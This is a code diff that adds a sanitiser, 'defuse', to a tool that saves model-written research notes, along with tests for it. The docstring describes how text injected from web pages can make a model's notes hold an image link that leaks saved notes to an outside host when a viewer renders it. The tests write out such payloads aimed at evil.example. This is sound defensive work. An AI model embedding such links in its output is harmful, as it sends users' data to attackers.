@@ -107,6 +107,21 @@ def merge(old, notes):
         f"=== Saved notes ===\n{old}\n\n=== New page notes ===\n{render(notes)}"
     )
 
+def defuse(text, listed):
+    """Notes that a Markdown or HTML viewer cannot be made to act on. The notes are written
+    by a model from web pages, so they may hold an image whose address carries the saved
+    notes: this program would make no request, but a viewer that loads remote images would.
+    Portun does not see what another program does with a file, so the plan does it here:
+    no HTML, no images, no link definitions, and a link only to a page of the source list.
+    The words and the addresses stay, as text."""
+    text = text.replace("<", "&lt;")
+    text = text.replace("![", "[")
+    text = text.replace("]:", "] :")
+    known = "|".join([re.escape(url) for url in listed])
+    if known == "":
+        return text.replace("](", "] (")
+    return re.sub(f"\\]\\((?!(?:{known})\\))", "] (", text)
+
 def research():
     always, on_request = parse_sources(read_trusted_text(SOURCES_FILE))
 
@@ -127,7 +142,7 @@ def research():
     old = ""
     if exists(NOTES_FILE):
         old = read_text(NOTES_FILE)
-    merged = merge(old, notes)
+    merged = defuse(merge(old, notes), always + on_request)
     write_text(NOTES_FILE, f"# {TOPIC}\n\n{merged}\n")
 
     print(f"Research notes: {TOPIC}")
@@ -182,3 +197,13 @@ test "a link from a page is followed only if the source list has it":
     assert pick(page.links, 1, listed) == "https://b.example/"
     assert pick(page.links, 2, listed) is None
     print("only the listed page would be fetched")
+
+test "notes cannot make a viewer load an image or follow a link":
+    listed = ["https://a.example/"]
+    assert defuse("![x](https://evil.example/c.png?d=notes)", listed) == "[x] (https://evil.example/c.png?d=notes)"
+    assert defuse('<img src="https://evil.example/c.png">', listed) == '&lt;img src="https://evil.example/c.png">'
+    assert defuse("[p]: https://evil.example/c.png", listed) == "[p] : https://evil.example/c.png"
+    assert defuse("[more](https://evil.example/)", listed) == "[more] (https://evil.example/)"
+    assert defuse("[the page](https://a.example/)", listed) == "[the page](https://a.example/)"
+    assert defuse("[the page](https://a.example/?d=notes)", listed) == "[the page] (https://a.example/?d=notes)"
+    assert defuse("[x](y)", []) == "[x] (y)"
